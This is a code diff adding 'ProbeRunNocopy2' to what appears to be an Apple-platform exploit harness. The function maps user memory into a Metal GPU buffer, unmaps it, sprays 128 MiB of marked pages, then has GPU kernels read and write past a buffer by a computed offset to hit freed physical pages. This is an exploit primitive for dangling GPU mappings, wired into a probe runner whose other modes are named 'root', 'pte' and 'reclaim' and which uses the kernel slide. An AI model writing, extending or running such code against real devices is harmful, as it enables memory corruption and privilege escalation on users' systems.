@@ -2520,6 +2520,123 @@ static void ProbeRunNocopy(uint64_t slide, void (^add)(NSString*)) {
     }
 }
 
+static void ProbeRunNocopy2(uint64_t slide, void (^add)(NSString*)) {
+    (void)slide;
+    @autoreleasepool {
+        id<MTLDevice> dev = MTLCreateSystemDefaultDevice();
+        id<MTLCommandQueue> q = dev ? [dev newCommandQueue] : nil;
+        if (!dev || !q) {
+            add(@"nocopy2: no Metal");
+            return;
+        }
+        NSString* src = @"#include <metal_stdlib>\nusing namespace metal;\n"
+                         "kernel void touch(device uint *b [[buffer(0)]], constant uint &idx [[buffer(1)]], constant uint &val [[buffer(2)]]) { b[idx] = val; }\n"
+                         "kernel void dump16k(device uint *b [[buffer(0)]], constant long &delta [[buffer(1)]], device uint *out [[buffer(2)]]) { device uint *p = (device uint *)((device char *)b + delta); for (uint i = 0; i < 4096; ++i) out[i] = p[i]; }\n"
+                         "kernel void poke(device uint *b [[buffer(0)]], constant long &delta [[buffer(1)]], constant uint &val [[buffer(2)]], device uint *out [[buffer(3)]]) { device uint *p = (device uint *)((device char *)b + delta); *p = val; out[0] = *p; }\n";
+        NSError* err = nil;
+        id<MTLLibrary> lib = [dev newLibraryWithSource:src options:nil error:&err];
+        id<MTLComputePipelineState> touchPso = lib ? [dev newComputePipelineStateWithFunction:[lib newFunctionWithName:@"touch"] error:nil] : nil;
+        id<MTLComputePipelineState> dumpPso = lib ? [dev newComputePipelineStateWithFunction:[lib newFunctionWithName:@"dump16k"] error:nil] : nil;
+        id<MTLComputePipelineState> pokePso = lib ? [dev newComputePipelineStateWithFunction:[lib newFunctionWithName:@"poke"] error:nil] : nil;
+        if (!touchPso || !dumpPso || !pokePso) {
+            add(@"nocopy2: pipeline fail");
+            return;
+        }
+        id<MTLBuffer> keeper = [dev newBufferWithLength:0x4000 options:MTLResourceStorageModeShared];
+        id<MTLBuffer> outBuf = [dev newBufferWithLength:0x7000 options:MTLResourceStorageModeShared];
+        uint64_t keeperAddr = (uint64_t)keeper.gpuAddress;
+        add([NSString stringWithFormat:@"nocopy2: keeper gpu=%#llx", (unsigned long long)keeperAddr]);
+
+        for (int trial = 0; trial < 8; ++trial) {
+            int variant = trial % 4;
+            uint8_t* region = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANON, -1, 0);
+            if (region == MAP_FAILED) { add(@"nocopy2: mmap failed"); return; }
+            memset(region, 0x77, 0x4000);
+            ((uint32_t*)region)[0] = 0x12345678u;
+            uint64_t victimAddr = 0;
+            BOOL touched = NO;
+            @autoreleasepool {
+                id<MTLBuffer> victim = [dev newBufferWithBytesNoCopy:region length:0x4000 options:MTLResourceStorageModeShared deallocator:nil];
+                if (!victim) { add(@"nocopy2: nil victim"); munmap(region, 0x4000); continue; }
+                victimAddr = (uint64_t)victim.gpuAddress;
+                uint32_t idx = 0, val = 0x11111111u;
+                id<MTLCommandBuffer> cb = [q commandBuffer];
+                id<MTLComputeCommandEncoder> enc = [cb computeCommandEncoder];
+                [enc setComputePipelineState:touchPso];
+                [enc setBuffer:victim offset:0 atIndex:0];
+                [enc setBytes:&idx length:sizeof(idx) atIndex:1];
+                [enc setBytes:&val length:sizeof(val) atIndex:2];
+                [enc dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
+                [enc endEncoding];
+                [cb commit];
+                [cb waitUntilCompleted];
+                touched = (((uint32_t*)region)[0] == 0x11111111u);
+            }
+            if (variant == 0) {
+                munmap(region, 0x4000);
+            } else if (variant == 1) {
+                usleep(50 * 1000);
+                munmap(region, 0x4000);
+            } else if (variant == 2) {
+                munmap(region, 0x4000);
+                usleep(200 * 1000);
+            } else {
+                usleep(300 * 1000);
+                munmap(region, 0x4000);
+                usleep(50 * 1000);
+            }
+            /* User-page spray: 8192 pages (128 MiB), every page gets a unique first word. */
+            enum { kNPages = 8192 };
+            size_t sprayLen = (size_t)kNPages * 0x4000u;
+            uint8_t* spray = mmap(NULL, sprayLen, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANON, -1, 0);
+            if (spray == MAP_FAILED) { add(@"nocopy2: spray mmap failed"); continue; }
+            for (int i = 0; i < kNPages; ++i) {
+                uint8_t* pg = spray + (size_t)i * 0x4000u;
+                memset(pg, 0x44, 0x4000);
+                ((uint32_t*)pg)[0] = 0x44440000u + (uint32_t)i;
+            }
+            long delta = (long)(victimAddr - keeperAddr);
+            id<MTLCommandBuffer> dcb = [q commandBuffer];
+            id<MTLComputeCommandEncoder> denc = [dcb computeCommandEncoder];
+            [denc setComputePipelineState:dumpPso];
+            [denc setBuffer:keeper offset:0 atIndex:0];
+            [denc setBytes:&delta length:sizeof(delta) atIndex:1];
+            [denc setBuffer:outBuf offset:0 atIndex:2];
+            [denc dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
+            [denc endEncoding];
+            [dcb commit];
+            [dcb waitUntilCompleted];
+            const uint32_t* w = (const uint32_t*)outBuf.contents;
+            int nz = 0, markerIdx = -1;
+            for (int i = 0; i < 4096; ++i) {
+                if (w[i]) nz++;
+                if (w[i] >= 0x44440000u && w[i] < 0x44440000u + (uint32_t)kNPages) markerIdx = i;
+            }
+            add([NSString stringWithFormat:@"nocopy2: trial=%d variant=%d victim=%#llx touched=%d status=%ld nz=%d w0=%08x w1=%08x markerIdx=%d",
+                 trial, variant, (unsigned long long)victimAddr, touched, (long)dcb.status, nz, w[0], w[1], markerIdx]);
+            if (markerIdx >= 0 && markerIdx == 0) {
+                uint32_t marker = 0xC0FFEE04u;
+                id<MTLCommandBuffer> pcb = [q commandBuffer];
+                id<MTLComputeCommandEncoder> penc = [pcb computeCommandEncoder];
+                [penc setComputePipelineState:pokePso];
+                [penc setBuffer:keeper offset:0 atIndex:0];
+                [penc setBytes:&delta length:sizeof(delta) atIndex:1];
+                [penc setBytes:&marker length:sizeof(marker) atIndex:2];
+                [penc setBuffer:outBuf offset:0 atIndex:3];
+                [penc dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
+                [penc endEncoding];
+                [pcb commit];
+                [pcb waitUntilCompleted];
+                int idx = (int)(w[0] - 0x44440000u);
+                uint32_t after = (idx >= 0 && idx < kNPages) ? ((uint32_t*)(spray + (size_t)idx * 0x4000u))[0] : 0;
+                add([NSString stringWithFormat:@"nocopy2: POUNCE trial=%d idx=%d cpu_after=%08x out=%08x status=%ld", trial, idx, after, ((const uint32_t*)outBuf.contents)[0], (long)pcb.status]);
+            }
+            munmap(spray, sprayLen);
+        }
+        add(@"nocopy2: done");
+    }
+}
+
 static pid_t ProbeFindPidByName(const char* want) {
     if (!want || !*want) return -1;
     int mib[4] = { CTL_KERN, KERN_PROC, KERN_PROC_ALL, 0 };
@@ -2700,6 +2817,7 @@ void ProbeRun(NSString* mode, void (^completion)(BOOL, NSString*)) {
     BOOL doReclaim = [probeMode isEqualToString:@"reclaim"];
     BOOL doPte = [probeMode isEqualToString:@"pte"];
     BOOL doNocopy = [probeMode isEqualToString:@"nocopy"];
+    BOOL doNocopy2 = [probeMode isEqualToString:@"nocopy2"];
     BOOL doRoot = [probeMode isEqualToString:@"root"] || doSbx;
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
       ProbeReportReset();
@@ -2875,6 +2993,9 @@ void ProbeRun(NSString* mode, void (^completion)(BOOL, NSString*)) {
       }
       if (doNocopy) {
         ProbeRunNocopy(info.kernelSlide, add);
+      }
+      if (doNocopy2) {
+        ProbeRunNocopy2(info.kernelSlide, add);
       }
 
       add([@"counters@pre-deinit " stringByAppendingString:ProbeCountersSummary()]);
